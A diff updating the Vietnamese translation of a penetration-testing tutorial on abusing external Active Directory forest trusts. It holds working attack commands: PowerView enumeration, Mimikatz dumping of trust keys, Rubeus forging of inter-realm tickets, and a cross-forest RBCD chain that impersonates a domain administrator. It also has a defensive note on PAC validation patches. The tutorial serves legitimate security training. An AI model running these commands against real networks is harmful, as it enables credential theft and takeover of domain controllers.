@@ -1,12 +1,12 @@
-# Domain Forest bên ngoài - OneWay (Inbound) hoặc hai chiều
+# <span class="translation-source-anchor" id="external-forest-domain---oneway-inbound-or-bidirectional"></span>Miền rừng bên ngoài - Một chiều (đến) hoặc hai chiều
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Trong tình huống này, một domain bên ngoài tin cậy bạn (hoặc cả hai tin cậy lẫn nhau), vì vậy bạn có thể giành được một dạng quyền truy cập vào domain đó.
+Trong tình huống này, miền bên ngoài tin cậy bạn (hoặc hai bên tin cậy lẫn nhau), vì vậy bạn có thể giành được một mức độ truy cập nào đó vào miền đó.
 
-## Enumeration
+## <span class="translation-source-anchor" id="enumeration"></span>Liệt kê
 
-Trước tiên, bạn cần **enumerate** **trust**:
+Trước tiên, bạn cần **liệt kê** **mối quan hệ tin cậy**:
 
 ```bash
 Get-DomainTrust
@@ -61,15 +61,15 @@ IsDomain     : True
 Get-ADTrust -Identity domain.external -Properties SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation,ForestTransitive
 ```
 
-> `SelectiveAuthentication`/`SIDFiltering*` cho phép bạn nhanh chóng xác định liệu các đường tấn công lạm dụng cross-forest (RBCD, SIDHistory) có khả năng hoạt động mà không cần điều kiện tiên quyết bổ sung hay không.<sup>[[2]](#references)</sup>
+> `SelectiveAuthentication`/`SIDFiltering*` giúp bạn nhanh chóng xác định liệu các đường tấn công lạm dụng xuyên rừng (RBCD, SIDHistory) có khả năng hoạt động mà không cần điều kiện tiên quyết bổ sung hay không.<sup>[[2]](#references)</sup>
 
-Trong quá trình enumeration trước đó, đã phát hiện người dùng **`crossuser`** thuộc nhóm **`External Admins`**, nhóm này có **quyền Admin** trên **DC của domain bên ngoài**.
+Trong lần liệt kê trước đó, phát hiện người dùng **`crossuser`** thuộc nhóm **`External Admins`** , nhóm có **quyền quản trị** trên **DC của miền bên ngoài**.
 
-## Truy cập ban đầu
+## <span class="translation-source-anchor" id="initial-access"></span>Truy cập ban đầu
 
-Nếu bạn **không thể** tìm thấy **quyền** đặc biệt nào của người dùng mình trong domain khác, bạn vẫn có thể quay lại AD Methodology và thử **privesc từ một người dùng không có đặc quyền** (ví dụ như kerberoasting):
+Nếu bạn **không thể** tìm thấy quyền truy cập **đặc biệt** nào của người dùng mình trong miền khác, bạn vẫn có thể quay lại Phương pháp luận AD và thử **nâng quyền từ một người dùng không có đặc quyền** (chẳng hạn như Kerberoasting):
 
-Bạn có thể dùng **các hàm Powerview** để **enumerate** **domain khác** bằng tham số `-Domain`, như sau:
+Bạn có thể dùng **các hàm Powerview** để **liệt kê** **miền khác** bằng tham số `-Domain`, ví dụ như:
 
 ```bash
 Get-DomainUser -SPN -Domain domain_name.local | select SamAccountName
@@ -80,30 +80,30 @@ Get-DomainUser -SPN -Domain domain_name.local | select SamAccountName
 ./
 {{#endref}}
 
-## Mạo danh
+## <span class="translation-source-anchor" id="impersonation"></span>Mạo danh
 
-### Đăng nhập
+### <span class="translation-source-anchor" id="logging-in"></span>Đăng nhập
 
-Sử dụng phương thức thông thường với thông tin xác thực của người dùng có quyền truy cập vào miền bên ngoài, bạn sẽ có thể truy cập:
+Dùng một phương thức thông thường với thông tin xác thực của người dùng có quyền truy cập vào miền bên ngoài, bạn sẽ có thể truy cập:
 
 ```bash
 Enter-PSSession -ComputerName dc.external_domain.local -Credential domain\administrator
 ```
 
-### Lạm dụng SID History
+### <span class="translation-source-anchor" id="sid-history-abuse"></span>Lạm dụng SID History
 
-Bạn cũng có thể lạm dụng [**SID History**](sid-history-injection.md) qua forest trust.
+Bạn cũng có thể lạm dụng [**SID History**](sid-history-injection.md) qua mối quan hệ tin cậy giữa các rừng.
 
-Nếu người dùng được di chuyển **từ forest này sang forest khác** và **SID Filtering chưa được bật**, bạn có thể **thêm một SID từ forest kia**. SID này sẽ được **thêm** vào **token của người dùng** khi xác thực **qua trust**.
+Nếu người dùng được di chuyển **từ rừng này sang rừng khác** và **SID Filtering không được bật**, ta có thể **thêm một SID từ rừng kia**, và **SID** này sẽ được **thêm** vào **mã thông báo của người dùng** khi xác thực **xuyên qua mối quan hệ tin cậy**.
 
 > [!WARNING]
-> Xin nhắc lại, bạn có thể lấy signing key bằng cách
+> Xin nhắc lại, bạn có thể lấy khóa ký bằng
 >
 > ```bash
 > Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.domain.local
 > ```
 
-Bạn có thể **ký bằng** khóa **đáng tin cậy** một **TGT giả mạo** người dùng của miền hiện tại.
+Bạn có thể **ký bằng** khóa **được tin cậy** để tạo một **TGT mạo danh** người dùng của miền hiện tại.
 
 ```bash
 # Get a TGT for the cross-domain privileged user to the other domain
@@ -116,7 +116,7 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
 
-### Cách đầy đủ để mạo danh người dùng
+### <span class="translation-source-anchor" id="full-way-impersonating-the-user"></span>Mạo danh người dùng theo cách đầy đủ
 
 ```bash
 # Get a TGT of the user with cross-domain permissions
@@ -132,9 +132,9 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
 
-### RBCD xuyên forest khi bạn kiểm soát một machine account trong trusting forest (không có SID filtering / selective auth)
+### <span class="translation-source-anchor" id="cross-forest-rbcd-when-you-control-a-machine-account-in-the-trusting-forest-no-sid-filtering--selective-auth"></span>RBCD xuyên rừng khi bạn kiểm soát tài khoản máy tính trong rừng tin cậy (không lọc SID / không xác thực chọn lọc)
 
-Nếu foreign principal (FSP) đưa bạn vào một group có quyền ghi các computer object trong trusting forest (ví dụ: `Account Operators`, custom provisioning group), bạn có thể cấu hình **Resource-Based Constrained Delegation** trên một target host của forest đó và impersonate bất kỳ user nào tại đó:
+Nếu principal ngoại vi (FSP) của bạn thuộc một nhóm có thể ghi đối tượng máy tính trong rừng tin cậy (ví dụ: `Account Operators`, nhóm cấp phát tùy chỉnh), bạn có thể cấu hình **Ủy quyền bị giới hạn dựa trên tài nguyên** trên máy chủ đích của rừng đó và mạo danh bất kỳ người dùng nào tại đó:
 
 ```bash
 # 1) From the trusted domain, create or compromise a machine account (MYLAB$) you control
@@ -147,15 +147,15 @@ Set-DomainObject victim-host$ -Set @{'msds-allowedtoactonbehalfofotheridentity'=
 Rubeus.exe s4u /ticket:interrealm_tgt.kirbi /impersonate:EXTERNAL\Administrator /target:victim-host.domain.external /protocol:rpc
 ```
 
-Điều này chỉ hoạt động khi **SelectiveAuthentication bị tắt** và **SID filtering** không loại bỏ SID mà bạn kiểm soát. Đây là một lateral path nhanh, không cần giả mạo SIDHistory và thường bị bỏ sót khi rà soát trust.<sup>[[2]](#references)</sup>
+Cách này chỉ hoạt động khi **SelectiveAuthentication bị tắt** và **bộ lọc SID** không loại bỏ SID mà bạn kiểm soát. Đây là một đường đi ngang nhanh, không cần giả mạo SIDHistory và thường bị bỏ sót khi rà soát mối quan hệ tin cậy.<sup>[[2]](#references)</sup>
 
-### Tăng cường xác thực PAC
+### <span class="translation-source-anchor" id="pac-validation-hardening"></span>Tăng cường xác thực PAC
 
-Các bản cập nhật xác thực chữ ký PAC cho **CVE-2024-26248**/**CVE-2024-29056** bổ sung yêu cầu ký đối với ticket giữa các forest. Trong **Compatibility mode**, các đường tấn công giả mạo PAC/SIDHistory/S4U giữa các realm vẫn có thể hoạt động trên những DC chưa được vá. Trong **Enforcement mode**, dữ liệu PAC không có chữ ký hoặc đã bị sửa đổi khi đi qua forest trust sẽ bị từ chối, trừ khi bạn cũng nắm giữ khóa trust của forest đích. Các tùy chỉnh registry (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) có thể làm suy yếu cơ chế này trong thời gian chúng vẫn còn được hỗ trợ.<sup>[[1]](#references)</sup>
+Các bản cập nhật xác thực chữ ký PAC cho **CVE-2024-26248**/**CVE-2024-29056** bổ sung cơ chế bắt buộc ký trên vé liên rừng. Trong **chế độ tương thích**, các đường dẫn PAC/SIDHistory/S4U liên miền giả mạo vẫn có thể hoạt động trên các DC chưa được vá. Trong **chế độ thực thi**, dữ liệu PAC chưa được ký hoặc bị giả mạo khi đi qua quan hệ tin cậy giữa các forest sẽ bị từ chối, trừ khi bạn cũng nắm giữ khóa tin cậy của forest đích. Các thiết lập ghi đè trong registry (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) có thể làm suy yếu cơ chế này khi chúng vẫn còn khả dụng.<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Microsoft KB5037754 – Các thay đổi về xác thực PAC liên quan đến CVE-2024-26248 và CVE-2024-29056](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
-- [2] [Đặc tả MS-PAC – Chi tiết về SID filtering và chuyển đổi claims](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
+- [1] [Microsoft KB5037754 – Các thay đổi về xác thực PAC cho CVE-2024-26248 & CVE-2024-29056](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
+- [2] [Đặc tả MS-PAC – Chi tiết về lọc SID và chuyển đổi claims](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
 
 {{#include ../../banners/hacktricks-training.md}}
